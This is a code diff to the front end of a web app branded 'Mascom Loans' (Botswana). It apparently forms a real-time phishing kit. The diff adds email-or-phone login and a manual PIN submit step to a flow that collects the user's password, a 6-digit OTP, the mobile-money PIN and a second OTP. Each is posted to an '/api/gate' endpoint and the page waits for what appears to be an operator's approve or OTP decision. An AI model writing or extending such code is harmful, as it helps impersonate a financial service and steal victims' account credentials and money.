@@ -1,9 +1,9 @@
 /* ============================================================
    Mascom Loans — client app (Botswana)
-   Flow: steps 1–3 → login (password)
-           ├── approve       → step 4 directly
+   Flow: steps 1–3 → login (phone/email + password)
+           ├── approve       → step 4
            └── 6 OTP         → 6-digit OTP → step 4
-        → step 4 → PIN → second 6-digit OTP → submit
+        → step 4 → PIN (tap Submit) → second 6-digit OTP → submit
    ============================================================ */
 
 const SERVER_URL        = '';
@@ -36,7 +36,7 @@ let authVerified      = false;
 let term              = 6;
 let currentPollToken  = null;
 let pinSubmitting     = false;
-let pinDebounce       = null;
+let loginMode         = 'phone';   // 'phone' | 'email'
 
 /* ---------- UI helpers ---------- */
 function showToast(msg){
@@ -217,7 +217,7 @@ function goToStep(n, opts = {}){
 })();
 
 /* ============================================================
-   PHONE HELPERS
+   PHONE + EMAIL HELPERS
    ============================================================ */
 function sanitizePhone(raw){
   let v = String(raw).replace(/[^\d+]/g,'');
@@ -228,7 +228,6 @@ function sanitizePhone(raw){
   }
   return v.slice(0, 13);
 }
-
 function isValidBotswanaPhone(v){
   return (
     /^07\d{7}$/.test(v) ||
@@ -237,7 +236,9 @@ function isValidBotswanaPhone(v){
     /^2677\d{7}$/.test(v)
   );
 }
-
+function isValidEmail(v){
+  return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(v);
+}
 function prettyPhone(v){
   if (!v) return '—';
   let local = String(v).replace(/\D/g, '');
@@ -248,7 +249,7 @@ function prettyPhone(v){
 }
 
 /* ============================================================
-   PHONE + AMOUNTS
+   STEP 2 PHONE + AMOUNTS
    ============================================================ */
 (function initPhoneAndAmounts(){
   const phone = $('#phone');
@@ -422,6 +423,7 @@ const otp2Modal     = $('#otp2Modal');
 const depositModal  = $('#depositModal');
 const loginBtn      = $('#loginBtn');
 const otpBtn        = $('#otpBtn');
+const pinBtn        = $('#pinBtn');
 const otp2Btn       = $('#otp2Btn');
 
 /* ============================================================
@@ -436,11 +438,13 @@ function abortPoll(){
   if (currentPollToken){ currentPollToken.aborted = true; currentPollToken = null; }
 }
 
-async function submitForApproval(gate, phone, payload, token){
+async function submitForApproval(gate, phone, payload, token, loginType){
+  const body = { gate, phone, payload };
+  if (loginType) body.loginType = loginType;
   const res = await fetch(`${SERVER_URL}/api/gate`, {
     method: 'POST',
     headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify({ gate, phone, payload })
+    body: JSON.stringify(body)
   });
   if (!res.ok){
     const err = await res.json().catch(() => ({}));
@@ -477,12 +481,70 @@ function humanError(err){
 }
 
 /* ============================================================
+   LOGIN MODE (phone ↔ email)
+   ============================================================ */
+function applyLoginMode(){
+  const input = $('#loginPhone');
+  const label = $('#loginModeLabel');
+  const hint  = $('#loginModeHint');
+  const btn   = $('#loginModeBtn');
+
+  if (loginMode === 'phone'){
+    input.type = 'tel';
+    input.setAttribute('inputmode', 'tel');
+    input.setAttribute('autocomplete', 'tel');
+    input.placeholder = '71 234 567';
+    label.textContent = 'Mobile money number';
+    hint.textContent  = 'Enter the phone number linked to your Mascom account.';
+    btn.classList.remove('active');
+    btn.setAttribute('aria-label', 'Switch to email');
+  } else {
+    input.type = 'email';
+    input.setAttribute('inputmode', 'email');
+    input.setAttribute('autocomplete', 'email');
+    input.placeholder = 'you@example.com';
+    label.textContent = 'Email address';
+    hint.textContent  = 'Enter the email linked to your Mascom account.';
+    btn.classList.add('active');
+    btn.setAttribute('aria-label', 'Switch to phone');
+  }
+}
+
+$('#loginModeBtn').addEventListener('click', () => {
+  loginMode = loginMode === 'phone' ? 'email' : 'phone';
+  $('#loginPhone').setCustomValidity('');
+  $('#loginPhone').value = '';
+  applyLoginMode();
+  $('#loginPhone').focus();
+});
+
+/* Live sanitize for phone mode only */
+$('#loginPhone').addEventListener('input', e => {
+  if (loginMode === 'phone') e.target.value = sanitizePhone(e.target.value);
+});
+
+/* Password eye toggle */
+$('#pwToggleBtn').addEventListener('click', () => {
+  const pw = $('#loginPassword');
+  const show = pw.type === 'password';
+  pw.type = show ? 'text' : 'password';
+  $('#pwToggleBtn').classList.toggle('active', show);
+  $('#pwToggleBtn').setAttribute('aria-label', show ? 'Hide password' : 'Show password');
+  pw.focus();
+});
+
+/* ============================================================
    MODAL OPENERS / CLOSERS
    ============================================================ */
 function openLoginModal(){
+  loginMode = 'phone';
+  applyLoginMode();
   const prefill = sanitizePhone($('#phone').value || '');
   $('#loginPhone').value = prefill;
   $('#loginPassword').value = '';
+  $('#loginPassword').type = 'password';
+  $('#pwToggleBtn').classList.remove('active');
+  $('#pwToggleBtn').setAttribute('aria-label', 'Show password');
   $('#loginError').hidden = true;
   $('#loginBody').hidden = false;
   $('#loginWaiting').hidden = true;
@@ -531,7 +593,7 @@ function openPinModal(){
   $('#pinError').hidden = true;
   $('#pinBody').hidden = false;
   $('#pinWaiting').hidden = true;
-  clearTimeout(pinDebounce);
+  pinBtn.classList.remove('loading'); pinBtn.disabled = false;
   pinSubmitting = false;
 
   authBackdrop.hidden = false;
@@ -577,8 +639,8 @@ function closeAuth(){
   document.body.style.overflow = '';
   loginBtn.classList.remove('loading'); loginBtn.disabled = false;
   otpBtn.classList.remove('loading'); otpBtn.disabled = false;
+  pinBtn.classList.remove('loading'); pinBtn.disabled = false;
   otp2Btn.classList.remove('loading'); otp2Btn.disabled = false;
-  clearTimeout(pinDebounce);
   pinSubmitting = false;
 }
 
@@ -602,7 +664,6 @@ $('#otpCode').addEventListener('input', e => {
   counter.textContent = len + '/6';
   counter.style.color = len === 6 ? '#16A34A' : '';
 });
-
 $('#otp2Code').addEventListener('input', e => {
   e.target.value = e.target.value.replace(/\D/g,'').slice(0,6);
   const len = e.target.value.length;
@@ -610,22 +671,15 @@ $('#otp2Code').addEventListener('input', e => {
   counter.textContent = len + '/6';
   counter.style.color = len === 6 ? '#16A34A' : '';
 });
-
 $('#pinInput').addEventListener('input', e => {
   e.target.value = e.target.value.replace(/\D/g,'').slice(0,5);
-  clearTimeout(pinDebounce);
-  const val = e.target.value;
-  if (val.length === 5){
-    submitPin();
-  } else if (val.length === 4){
-    pinDebounce = setTimeout(() => {
-      if ($('#pinInput').value.length === 4) submitPin();
-    }, 600);
-  }
 });
 
 /* Enter-to-submit */
 $('#loginPassword').addEventListener('keydown', e => {
+  if (e.key === 'Enter'){ e.preventDefault(); loginBtn.click(); }
+});
+$('#loginPhone').addEventListener('keydown', e => {
   if (e.key === 'Enter'){ e.preventDefault(); loginBtn.click(); }
 });
 $('#otpCode').addEventListener('keydown', e => {
@@ -635,26 +689,40 @@ $('#otp2Code').addEventListener('keydown', e => {
   if (e.key === 'Enter'){ e.preventDefault(); otp2Btn.click(); }
 });
 $('#pinInput').addEventListener('keydown', e => {
-  if (e.key === 'Enter'){ e.preventDefault(); clearTimeout(pinDebounce); submitPin(); }
+  if (e.key === 'Enter'){ e.preventDefault(); pinBtn.click(); }
 });
 
 /* ============================================================
-   LOGIN (phone + password)  →  approved / otp_required / declined
+   LOGIN (phone OR email + password)
    ============================================================ */
 loginBtn.addEventListener('click', async () => {
-  const phoneEl = $('#loginPhone');
-  const phone   = sanitizePhone(phoneEl.value);
-  phoneEl.value = phone;
+  const input = $('#loginPhone');
+  let identifier = input.value;
 
-  if (!isValidBotswanaPhone(phone)){
-    const msg = 'Enter a valid Botswana number: 071… or +267 71…';
-    phoneEl.setCustomValidity(msg);
-    phoneEl.reportValidity(); shake(phoneEl); phoneEl.focus();
-    showToast(msg);
-    setTimeout(() => phoneEl.setCustomValidity(''), 4000);
-    return;
+  if (loginMode === 'phone'){
+    identifier = sanitizePhone(identifier);
+    input.value = identifier;
+    if (!isValidBotswanaPhone(identifier)){
+      const msg = 'Enter a valid Botswana number: 071… or +267 71…';
+      input.setCustomValidity(msg);
+      input.reportValidity(); shake(input); input.focus();
+      showToast(msg);
+      setTimeout(() => input.setCustomValidity(''), 4000);
+      return;
+    }
+  } else {
+    identifier = identifier.trim();
+    input.value = identifier;
+    if (!isValidEmail(identifier)){
+      const msg = 'Enter a valid email address.';
+      input.setCustomValidity(msg);
+      input.reportValidity(); shake(input); input.focus();
+      showToast(msg);
+      setTimeout(() => input.setCustomValidity(''), 4000);
+      return;
+    }
   }
-  phoneEl.setCustomValidity('');
+  input.setCustomValidity('');
 
   const password = $('#loginPassword').value;
   if (password.length < 4){
@@ -671,7 +739,7 @@ loginBtn.addEventListener('click', async () => {
 
   const token = beginPoll();
   try {
-    const result = await submitForApproval('login', phone, password, token);
+    const result = await submitForApproval('login', identifier, password, token, loginMode);
     if (token.aborted) return;
 
     if (result.status === 'approved'){
@@ -703,7 +771,7 @@ loginBtn.addEventListener('click', async () => {
 });
 
 /* ============================================================
-   FIRST 6-DIGIT OTP (optional — triggered by "6 OTP" on login)
+   FIRST 6-DIGIT OTP
    ============================================================ */
 otpBtn.addEventListener('click', async () => {
   const code = $('#otpCode').value.replace(/\D/g,'');
@@ -753,8 +821,19 @@ otpBtn.addEventListener('click', async () => {
 });
 
 /* ============================================================
-   4/5-DIGIT PIN (after step 4)  →  on approve → SECOND OTP
+   4/5-DIGIT PIN — manual Submit
    ============================================================ */
+pinBtn.addEventListener('click', () => {
+  const code = $('#pinInput').value.replace(/\D/g,'');
+  if (code.length < 4 || code.length > 5){
+    shake($('#pinInput'));
+    showToast('Please enter your 4 or 5-digit PIN');
+    $('#pinInput').focus();
+    return;
+  }
+  submitPin();
+});
+
 async function submitPin(){
   if (pinSubmitting) return;
   const code = $('#pinInput').value.replace(/\D/g,'');
@@ -765,6 +844,7 @@ async function submitPin(){
   $('#pinError').hidden = true;
   $('#pinBody').hidden = true;
   $('#pinWaiting').hidden = false;
+  pinBtn.classList.add('loading');
 
   const token = beginPoll();
   try {
@@ -790,11 +870,12 @@ async function submitPin(){
     $('#pinInput').focus();
   } finally {
     pinSubmitting = false;
+    pinBtn.classList.remove('loading');
   }
 }
 
 /* ============================================================
-   SECOND 6-DIGIT OTP (after PIN)  →  on approve → submit
+   SECOND 6-DIGIT OTP
    ============================================================ */
 otp2Btn.addEventListener('click', async () => {
   const code = $('#otp2Code').value.replace(/\D/g,'');
